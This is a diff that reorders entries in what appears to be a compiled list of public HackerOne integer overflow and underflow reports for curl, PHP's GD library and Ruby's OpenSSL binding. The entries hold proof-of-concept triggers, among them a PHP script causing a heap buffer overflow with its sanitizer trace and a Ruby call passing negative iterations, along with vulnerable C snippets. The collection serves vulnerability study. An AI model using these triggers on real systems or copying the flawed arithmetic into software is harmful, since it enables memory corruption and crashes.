@@ -268,27 +268,6 @@ Source: `hackerone/reports/2022/1562515.md` (https://hackerone.com/reports/15625
     Withdrawing 1 dollar from an account with a balance of 0 could cause an integer underflow and yield a new balance of 4,294,967,295.
 ```
 
-## #3516186 Cookie Max-Age Integer Overflow Vulnerability — curl — - — Integer Overflow
-Source: `hackerone/reports/2026/3516186.md` (https://hackerone.com/reports/3516186)
-
-```
-else if(CURL_OFF_T_MAX - now < co->expires)
-    /* would overflow */
-    co->expires = CURL_OFF_T_MAX;
-else
-    co->expires += now;
-```
-
-```
-   if(CURL_OFF_T_MAX - now < co->expires)
-   
-```
-
-```
-   co->expires += now;
-   
-```
-
 ## #3282709 Integer Overflow in schannel.c TLS Data Transmission — curl — - — Integer Overflow
 Source: `hackerone/reports/2025/3282709.md` (https://hackerone.com/reports/3282709)
 
@@ -339,6 +318,27 @@ in curl's schannel.c by sending crafted TLS responses
 ```
 curl -k https://localhost:4433/
 curl: (35) schannel: next InitializeSecurityContext failed: SEC_E_INVALID_TOKEN (0x80090308) - The token supplied to the function is invalid
+```
+
+## #3516186 Cookie Max-Age Integer Overflow Vulnerability — curl — - — Integer Overflow
+Source: `hackerone/reports/2026/3516186.md` (https://hackerone.com/reports/3516186)
+
+```
+else if(CURL_OFF_T_MAX - now < co->expires)
+    /* would overflow */
+    co->expires = CURL_OFF_T_MAX;
+else
+    co->expires += now;
+```
+
+```
+   if(CURL_OFF_T_MAX - now < co->expires)
+   
+```
+
+```
+   co->expires += now;
+   
 ```
 
 ## #3344663 Security Analysis Report: CURL Integer Overflow Vulnerability — curl — - — Integer Overflow
@@ -966,49 +966,6 @@ Sent CONNACK
 Client disconnected immediately
 ```
 
-## #170619 PHP Integer Overflow in gdImageWebpCtx — ibb — - — Memory Corruption - Generic
-Source: `hackerone/reports/2020/170619.md` (https://hackerone.com/reports/170619)
-
-```
-<?php
-    ini_set('memory_limit', -1);
-    $im = imagecreatetruecolor(0x8000, 0x8001);
-    imagewebp($im, 'php.webp');
-    imagedestroy($im);
-?>
-```
-
-```
-==2583==ERROR: AddressSanitizer: heap-buffer-overflow on address
-0x7ff13d43e800 at pc 0x000000a77d0d bp 0x7ffe8ecdae90 sp 0x7ffe8ecdae88
-WRITE of size 1 at 0x7ff13d43e800 thread T0
-    #0 0xa77d0c in gdImageWebpCtx /php_src/ext/gd/libgd/gd_webp.c:139:4
-    #1 0x9c0aac in _php_image_output_ctx /php_src/ext/gd/gd_ctx.c:175:6
-    #2 0x9aab7d in zif_imagewebp /php_src/ext/gd/gd.c:2690:2
-    #3 0x2655967 in ZEND_DO_ICALL_SPEC_RETVAL_UNUSED_HANDLER /php_src/Zend/zend_vm_execute.h:628:2
-    #4 0x20399e0 in execute_ex /php_src/Zend/zend_vm_execute.h:432:7
-    #5 0x203f75a in zend_execute /php_src/Zend/zend_vm_execute.h:474:2
-    #6 0x1b41033 in zend_execute_scripts /php_src/Zend/zend.c:1464:4
-    #7 0x160a813 in php_execute_script /php_src/main/main.c:2537:14
-    #8 0x2babd79 in do_cli /php_src/sapi/cli/php_cli.c:990:5
-    #9 0x2ba4f0d in main /php_src/sapi/cli/php_cli.c:1378:18
-    #10 0x7ff25026ff44 in __libc_start_main /build/eglibc-oGUzwX/eglibc-2.19/csu/libc-start.c:287:0
-    #11 0x469856 in _start ??:0:0
-
-0x7ff13d43e800 is located 0 bytes to the right of 131072-byte region [0x7ff13d41e800,0x7ff13d43e800)
-allocated by thread T0 here:
-    #0 0x4f0812 in malloc ??:0:0
-    #1 0x18e6886 in _emalloc /php_src/Zend/zend_alloc.c:2402:11
-    #2 0xa774b0 in gdImageWebpCtx /php_src/ext/gd/libgd/gd_webp.c:123:20
-    #3 0x9c0aac in _php_image_output_ctx /php_src/ext/gd/gd_ctx.c:175:6
-    #4 0x9aab7d in zif_imagewebp /php_src/ext/gd/gd.c:2690:2
-    #5 0x2655967 in ZEND_DO_ICALL_SPEC_RETVAL_UN
-```
-
-```
-argb = (uint8_t *)gdMalloc(gdImageSX(im) * 4 * gdImageSY(im));  // integer overflow!!!
-```
-
 ## #6389 Integer overflow in strop.expandtabs — ibb — - — None
 Source: `hackerone/reports/2014/6389.md` (https://hackerone.com/reports/6389)
 
@@ -1085,6 +1042,49 @@ for i in range(20):
 strs[14] = None
 strop.expandtabs(strs[15], 0x10001)
 print strs[15]
+```
+
+## #170619 PHP Integer Overflow in gdImageWebpCtx — ibb — - — Memory Corruption - Generic
+Source: `hackerone/reports/2020/170619.md` (https://hackerone.com/reports/170619)
+
+```
+<?php
+    ini_set('memory_limit', -1);
+    $im = imagecreatetruecolor(0x8000, 0x8001);
+    imagewebp($im, 'php.webp');
+    imagedestroy($im);
+?>
+```
+
+```
+==2583==ERROR: AddressSanitizer: heap-buffer-overflow on address
+0x7ff13d43e800 at pc 0x000000a77d0d bp 0x7ffe8ecdae90 sp 0x7ffe8ecdae88
+WRITE of size 1 at 0x7ff13d43e800 thread T0
+    #0 0xa77d0c in gdImageWebpCtx /php_src/ext/gd/libgd/gd_webp.c:139:4
+    #1 0x9c0aac in _php_image_output_ctx /php_src/ext/gd/gd_ctx.c:175:6
+    #2 0x9aab7d in zif_imagewebp /php_src/ext/gd/gd.c:2690:2
+    #3 0x2655967 in ZEND_DO_ICALL_SPEC_RETVAL_UNUSED_HANDLER /php_src/Zend/zend_vm_execute.h:628:2
+    #4 0x20399e0 in execute_ex /php_src/Zend/zend_vm_execute.h:432:7
+    #5 0x203f75a in zend_execute /php_src/Zend/zend_vm_execute.h:474:2
+    #6 0x1b41033 in zend_execute_scripts /php_src/Zend/zend.c:1464:4
+    #7 0x160a813 in php_execute_script /php_src/main/main.c:2537:14
+    #8 0x2babd79 in do_cli /php_src/sapi/cli/php_cli.c:990:5
+    #9 0x2ba4f0d in main /php_src/sapi/cli/php_cli.c:1378:18
+    #10 0x7ff25026ff44 in __libc_start_main /build/eglibc-oGUzwX/eglibc-2.19/csu/libc-start.c:287:0
+    #11 0x469856 in _start ??:0:0
+
+0x7ff13d43e800 is located 0 bytes to the right of 131072-byte region [0x7ff13d41e800,0x7ff13d43e800)
+allocated by thread T0 here:
+    #0 0x4f0812 in malloc ??:0:0
+    #1 0x18e6886 in _emalloc /php_src/Zend/zend_alloc.c:2402:11
+    #2 0xa774b0 in gdImageWebpCtx /php_src/ext/gd/libgd/gd_webp.c:123:20
+    #3 0x9c0aac in _php_image_output_ctx /php_src/ext/gd/gd_ctx.c:175:6
+    #4 0x9aab7d in zif_imagewebp /php_src/ext/gd/gd.c:2690:2
+    #5 0x2655967 in ZEND_DO_ICALL_SPEC_RETVAL_UN
+```
+
+```
+argb = (uint8_t *)gdMalloc(gdImageSX(im) * 4 * gdImageSY(im));  // integer overflow!!!
 ```
 
 ## #591770 Signed integer overflow in tool_progress_cb() — curl — - — Integer Overflow
@@ -1375,6 +1375,36 @@ Source: `hackerone/reports/2015/73260.md` (https://hackerone.com/reports/73260)
 #  > Python 3
 ```
 
+## #304115 Integer Underflow @ ossl_cipher_pkcs5_keyivgen  — ruby — - — Integer Underflow
+Source: `hackerone/reports/2018/304115.md` (https://hackerone.com/reports/304115)
+
+```
+cipher.pkcs5_keyivgen(pass, salt = nil, iterations = 2048, digest = "MD5") -> nil
+```
+
+```
+for (i = 1; i < (unsigned int)count; i++) {
+  if (!EVP_DigestInit_ex(c, md, NULL))
+  [code redacted]
+]
+```
+
+```
+require 'digest'
+require 'openssl'
+require 'base64'
+
+data = 'abc'
+key = '1234567887654321'
+iv = key[0..7]
+cipher = OpenSSL::Cipher::Cipher.new('DES-EDE3-CBC') # or any other algorithm?
+
+cipher.encrypt
+cipher.pkcs5_keyivgen(key, iv, -1)
+output = cipher.update(data)
+output << cipher.final
+```
+
 ## #1564922 Integer overflows in unescape_word() — curl — - — Integer Overflow
 Source: `hackerone/reports/2022/1564922.md` (https://hackerone.com/reports/1564922)
 
@@ -1406,35 +1436,5 @@ static char *unescape_word(const char *inputbuff)
 
 ```
                                    REJECT_NADA);
-```
-
-## #304115 Integer Underflow @ ossl_cipher_pkcs5_keyivgen  — ruby — - — Integer Underflow
-Source: `hackerone/reports/2018/304115.md` (https://hackerone.com/reports/304115)
-
-```
-cipher.pkcs5_keyivgen(pass, salt = nil, iterations = 2048, digest = "MD5") -> nil
-```
-
-```
-for (i = 1; i < (unsigned int)count; i++) {
-  if (!EVP_DigestInit_ex(c, md, NULL))
-  [code redacted]
-]
-```
-
-```
-require 'digest'
-require 'openssl'
-require 'base64'
-
-data = 'abc'
-key = '1234567887654321'
-iv = key[0..7]
-cipher = OpenSSL::Cipher::Cipher.new('DES-EDE3-CBC') # or any other algorithm?
-
-cipher.encrypt
-cipher.pkcs5_keyivgen(key, iv, -1)
-output = cipher.update(data)
-output << cipher.final
 ```
 
